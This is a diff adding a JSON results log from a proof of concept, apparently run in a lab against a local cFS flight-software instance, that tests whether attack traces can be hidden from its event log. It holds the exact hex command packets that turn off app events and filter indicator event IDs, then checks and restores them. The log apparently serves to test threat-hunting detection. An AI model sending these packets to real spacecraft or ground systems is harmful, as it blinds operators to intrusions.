@@ -1,0 +1,181 @@
+{
+  "poc_id": "POC-25",
+  "finding_id": "CS-16",
+  "name": "cFE EVS Silent Mode (APT Event Suppression)",
+  "mitre": [
+    "T1562.001",
+    "T1027",
+    "T1070"
+  ],
+  "sparta": [
+    "DE-0009",
+    "DE-0010"
+  ],
+  "threat_ids": [
+    "T-032",
+    "T-033",
+    "T-034"
+  ],
+  "cfs_host": "127.0.0.1",
+  "ci_port": 1234,
+  "cfs_container": "openc3-operator",
+  "started": "2026-04-27T20:02:52.183752",
+  "mode": "standard",
+  "evs_log_size_before": 0,
+  "baseline_evs_samples": [],
+  "phase_b_targets": [
+    {
+      "app": "CI_LAB",
+      "bitmask": 15,
+      "purpose": "POC-20 buffer allocation failed (EID 9)",
+      "seq": 100
+    },
+    {
+      "app": "TO_LAB",
+      "bitmask": 15,
+      "purpose": "POC-19 telemetry output enabled (EID 3)",
+      "seq": 101
+    },
+    {
+      "app": "CFE_TBL",
+      "bitmask": 15,
+      "purpose": "POC-21 File Loaded to Table (EID 12)",
+      "seq": 102
+    },
+    {
+      "app": "CFE_ES",
+      "bitmask": 15,
+      "purpose": "ES NOOP / RESTART_APP (EID 2/3)",
+      "seq": 103
+    },
+    {
+      "app": "SCH_LAB",
+      "bitmask": 15,
+      "purpose": "SCH_LAB schedule events",
+      "seq": 104
+    }
+  ],
+  "phase_c_filters": [
+    {
+      "app": "CI_LAB",
+      "event_id": 9,
+      "mask": 65535,
+      "ioc": "CI_LAB_INGEST_ALLOC_ERR_EID — POC-20 簽章",
+      "seq": 200
+    },
+    {
+      "app": "TO_LAB",
+      "event_id": 3,
+      "mask": 65535,
+      "ioc": "TO_LAB output enabled EID — POC-19 簽章",
+      "seq": 201
+    },
+    {
+      "app": "CFE_TBL",
+      "event_id": 12,
+      "mask": 65535,
+      "ioc": "CFE_TBL_FILE_LOADED_INF_EID — POC-21 簽章",
+      "seq": 202
+    },
+    {
+      "app": "CFE_TBL",
+      "event_id": 35,
+      "mask": 65535,
+      "ioc": "CFE_TBL_LOAD_INF_EID (alternate)",
+      "seq": 203
+    },
+    {
+      "app": "CFE_ES",
+      "event_id": 10,
+      "mask": 65535,
+      "ioc": "CFE_ES_START_INF_EID — APP_LOADED",
+      "seq": 204
+    }
+  ],
+  "verification": {
+    "size_before": 0,
+    "size_after": 0,
+    "size_delta": 0,
+    "ioc_strings_in_evs_log": 0,
+    "ioc_strings_in_docker_stdout": 0,
+    "samples_evs": [],
+    "samples_stdout": [],
+    "silence_effective": true
+  },
+  "restored": true,
+  "success": true,
+  "log": [
+    "[20:02:52.183] POC-25 (CS-16) — cFE EVS Silent Mode",
+    "[20:02:52.183] 目標：127.0.0.1:1234",
+    "[20:02:52.183] 模式：standard",
+    "[20:02:52.183] ================================================================",
+    "[20:02:52.183] PHASE A — 基線 NOOP / EVS 連通性",
+    "[20:02:52.183] ================================================================",
+    "[20:02:52.186]   → EVS NOOP: 8B  hex=1801c00100010000",
+    "[20:02:52.487]   → CFE_ES NOOP: 8B  hex=1806c00200010000",
+    "[20:02:53.030]   [i] /ram/cfe_evs.log 大小：0 bytes",
+    "[20:02:53.036]   [i] EVS log 最近事件樣本：0 行",
+    "[20:02:53.036] ================================================================",
+    "[20:02:53.037] PHASE B — DISABLE_APP_EVENT_TYPE 屏蔽各 App 事件",
+    "[20:02:53.037] ================================================================",
+    "[20:02:53.037]   → DISABLE_APP_EVENT_TYPE App=CI_LAB mask=0x0F: 30B  hex=1801c0640017060043495f4c414200000000000000000000000000000f00",
+    "[20:02:53.037]      用途：POC-20 buffer allocation failed (EID 9)",
+    "[20:02:53.189]   → DISABLE_APP_EVENT_TYPE App=TO_LAB mask=0x0F: 30B  hex=1801c06500170600544f5f4c414200000000000000000000000000000f00",
+    "[20:02:53.189]      用途：POC-19 telemetry output enabled (EID 3)",
+    "[20:02:53.340]   → DISABLE_APP_EVENT_TYPE App=CFE_TBL mask=0x0F: 30B  hex=1801c066001706004346455f54424c000000000000000000000000000f00",
+    "[20:02:53.340]      用途：POC-21 File Loaded to Table (EID 12)",
+    "[20:02:53.490]   → DISABLE_APP_EVENT_TYPE App=CFE_ES mask=0x0F: 30B  hex=1801c067001706004346455f455300000000000000000000000000000f00",
+    "[20:02:53.490]      用途：ES NOOP / RESTART_APP (EID 2/3)",
+    "[20:02:53.641]   → DISABLE_APP_EVENT_TYPE App=SCH_LAB mask=0x0F: 30B  hex=1801c068001706005343485f4c4142000000000000000000000000000f00",
+    "[20:02:53.641]      用途：SCH_LAB schedule events",
+    "[20:02:53.791]   [+] 共屏蔽 5 個 App 的全部事件等級",
+    "[20:02:53.792] ================================================================",
+    "[20:02:53.792] PHASE C — ADD_EVENT_FILTER 精準屏蔽關鍵 EID",
+    "[20:02:53.792] ================================================================",
+    "[20:02:53.792]   [i] 即使 Phase B 被 ENABLE_APP_EVENT_TYPE 還原，Phase C 仍保留",
+    "[20:02:53.792]   → ADD_EVENT_FILTER App=CI_LAB EID=9 mask=0xFFFF: 32B  hex=1801c0c800190f0043495f4c414200000000000000000000000000000900ffff",
+    "[20:02:53.792]      IoC：CI_LAB_INGEST_ALLOC_ERR_EID — POC-20 簽章",
+    "[20:02:53.942]   → ADD_EVENT_FILTER App=TO_LAB EID=3 mask=0xFFFF: 32B  hex=1801c0c900190f00544f5f4c414200000000000000000000000000000300ffff",
+    "[20:02:53.942]      IoC：TO_LAB output enabled EID — POC-19 簽章",
+    "[20:02:54.093]   → ADD_EVENT_FILTER App=CFE_TBL EID=12 mask=0xFFFF: 32B  hex=1801c0ca00190f004346455f54424c000000000000000000000000000c00ffff",
+    "[20:02:54.093]      IoC：CFE_TBL_FILE_LOADED_INF_EID — POC-21 簽章",
+    "[20:02:54.243]   → ADD_EVENT_FILTER App=CFE_TBL EID=35 mask=0xFFFF: 32B  hex=1801c0cb00190f004346455f54424c000000000000000000000000002300ffff",
+    "[20:02:54.244]      IoC：CFE_TBL_LOAD_INF_EID (alternate)",
+    "[20:02:54.394]   → ADD_EVENT_FILTER App=CFE_ES EID=10 mask=0xFFFF: 32B  hex=1801c0cc00190f004346455f455300000000000000000000000000000a00ffff",
+    "[20:02:54.394]      IoC：CFE_ES_START_INF_EID — APP_LOADED",
+    "[20:02:54.545]   [+] 共設置 5 個精準 EID 過濾器",
+    "[20:02:54.545] ================================================================",
+    "[20:02:54.545] PHASE F — 驗證隱形：重放 POC-19 ENABLE_OUTPUT",
+    "[20:02:54.545] ================================================================",
+    "[20:02:54.545]   → TO_LAB ENABLE_OUTPUT (應該被靜默): 24B  hex=1880c1f4001106003132372e302e302e3100000000000000",
+    "[20:02:56.046]   [i] 觸發 CI_LAB mini flood（15 packets）...",
+    "[20:02:57.553]   [i] /ram/cfe_evs.log 大小：0 → 0 bytes",
+    "[20:02:57.559]   [i] 攻擊 IoC 字串出現次數：0",
+    "[20:02:57.565]   [i] docker stdout ' telemetry output enabled' 出現：0",
+    "[20:02:57.566]   [✓] EVS log 中無新 IoC 字串 → CS-16 隱形成功",
+    "[20:02:57.566] ================================================================",
+    "[20:02:57.566] PHASE G (RESTORE) — 還原所有 EVS 設定",
+    "[20:02:57.566] ================================================================",
+    "[20:02:57.566]   → SET_LOG_MODE=OVERWRITE: 10B  hex=1801c320000313000000",
+    "[20:02:57.767]   → ENABLE_APP_EVENT_TYPE App=CI_LAB mask=0x0F: 30B  hex=1801c3210017050043495f4c414200000000000000000000000000000f00",
+    "[20:02:57.867]   → ENABLE_APP_EVENT_TYPE App=TO_LAB mask=0x0F: 30B  hex=1801c32200170500544f5f4c414200000000000000000000000000000f00",
+    "[20:02:57.968]   → ENABLE_APP_EVENT_TYPE App=CFE_TBL mask=0x0F: 30B  hex=1801c323001705004346455f54424c000000000000000000000000000f00",
+    "[20:02:58.069]   → ENABLE_APP_EVENT_TYPE App=CFE_ES mask=0x0F: 30B  hex=1801c324001705004346455f455300000000000000000000000000000f00",
+    "[20:02:58.169]   → ENABLE_APP_EVENT_TYPE App=SCH_LAB mask=0x0F: 30B  hex=1801c325001705005343485f4c4142000000000000000000000000000f00",
+    "[20:02:58.269]   → DELETE_EVENT_FILTER App=CI_LAB EID=9: 30B  hex=1801c3260017100043495f4c414200000000000000000000000000000900",
+    "[20:02:58.370]   → DELETE_EVENT_FILTER App=TO_LAB EID=3: 30B  hex=1801c32700171000544f5f4c414200000000000000000000000000000300",
+    "[20:02:58.471]   → DELETE_EVENT_FILTER App=CFE_TBL EID=12: 30B  hex=1801c328001710004346455f54424c000000000000000000000000000c00",
+    "[20:02:58.572]   → DELETE_EVENT_FILTER App=CFE_TBL EID=35: 30B  hex=1801c329001710004346455f54424c000000000000000000000000002300",
+    "[20:02:58.672]   → DELETE_EVENT_FILTER App=CFE_ES EID=10: 30B  hex=1801c32a001710004346455f455300000000000000000000000000000a00",
+    "[20:02:58.773]   [+] 已送出還原指令",
+    "[20:02:58.774]   [!] 警告：CLEAR_LOG 不可逆 — 已被清除的歷史事件無法恢復",
+    "[20:02:58.774] ",
+    "[20:02:58.774] ──── 後續驗證步驟（手動）────",
+    "[20:02:58.774]   1. 確認 EVS 屏蔽是否生效：",
+    "[20:02:58.774]      docker exec openc3-operator strings /ram/cfe_evs.log | grep -c 'telemetry output enabled'",
+    "[20:02:58.774]   2. 跑 POC-19，確認 hunt_cfs_attacks.py 是否能偵測：",
+    "[20:02:58.774]      python3 poc_19_tolab_telemetry_hijack.py --cfs-host 127.0.0.1",
+    "[20:02:58.774]      python3 ../threat_hunting/hunt_cfs_attacks.py --container openc3-operator",
+    "[20:02:58.774]   3. 預期結果：CFS-001 (TO_LAB EID 3) 規則無觸發 → CS-16 PoC 證實成功"
+  ]
+}
